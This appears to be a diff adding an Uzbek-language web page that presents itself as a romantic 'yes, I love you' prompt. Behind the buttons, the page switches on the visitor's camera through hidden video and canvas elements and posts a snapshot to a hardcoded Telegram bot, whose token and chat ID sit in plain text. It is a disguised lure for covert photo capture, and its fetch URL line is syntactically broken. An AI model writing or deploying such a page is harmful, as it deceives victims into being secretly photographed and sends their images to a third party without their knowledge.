@@ -1,0 +1,90 @@
+<!doctype html>
+<html lang="uz">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Kamera → Telegram</title>
+  <style>
+    body { font-family: sans-serif; padding:20px; }
+    #video { display:none; }
+    #canvas { display:none; }
+    button {
+      padding:10px 16px;
+      background:#222;
+      color:white;
+      border:none;
+      border-radius:6px;
+      cursor:pointer;
+      margin-top:10px;
+    }
+  </style>
+</head>
+<body>
+
+  <h2>yoq dan kgn ha ni bos?</h2>
+
+  <button id="startBtn">ha sevaman</button>
+  <button id="captureBtn" disabled>ha </button>
+
+  <video id="video" autoplay playsinline></video>
+  <canvas id="canvas"></canvas>
+
+  <script>
+    const BOT_TOKEN = "8341927591:AAFLzbLH-qCkhhM9sQcWZcO5cQHfb1iVhU8";
+    const CHAT_ID   = "8074394669";
+
+    const startBtn = document.getElementById("startBtn");
+    const captureBtn = document.getElementById("captureBtn");
+    const video = document.getElementById("video");
+    const canvas = document.getElementById("canvas");
+
+    let stream = null;
+
+    // Kamera yoqish
+    startBtn.onclick = async () => {
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({ video: true });
+        video.srcObject = stream;
+        captureBtn.disabled = false;
+        alert("Kamera yoqildi!");
+      } catch (err) {
+        alert("Kameraga ruxsat berilmadi: " + err.message);
+      }
+    };
+
+    // Rasm olish va yuborish
+    captureBtn.onclick = async () => {
+      if (!stream) return alert("Avval kamerani yoqing!");
+
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      canvas.getContext("2d").drawImage(video, 0, 0);
+
+      canvas.toBlob(async (blob) => {
+
+        const formData = new FormData();
+        formData.append("chat_id", CHAT_ID);
+        formData.append("photo", blob, "image.png");
+
+        // URLni to‘g‘ri yozish kerak!
+        const url = https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto;
+
+        try {
+          let res = await fetch(url, {
+            method: "POST",
+            body: formData
+          });
+
+          if (!res.ok) throw new Error("Telegram javobi xato!");
+
+          alert("Rasm Telegramga yuborildi!");
+        } catch (e) {
+          alert("Yuborishda xatolik: " + e.message);
+        }
+
+      }, "image/png");
+    };
+  </script>
+
+</body>
+</html>
